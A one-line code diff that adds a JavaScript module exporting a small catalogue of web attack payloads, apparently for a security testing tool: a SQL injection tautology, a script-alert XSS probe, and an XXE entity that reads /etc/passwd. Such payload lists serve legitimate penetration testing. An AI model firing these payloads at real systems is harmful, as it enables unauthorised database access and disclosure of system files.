@@ -1,0 +1,1 @@
+var P={"SQL Injection":[{t:"Error-based",p:"' OR 1=1--"}],XSS:[{t:"Script",p:"<script>alert(1)</script>"}],XXE:[{t:"File Read",p:"<?xml version=\"1.0\"?><!DOCTYPE x [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><x>&xxe;</x>"}]};module.exports=P;
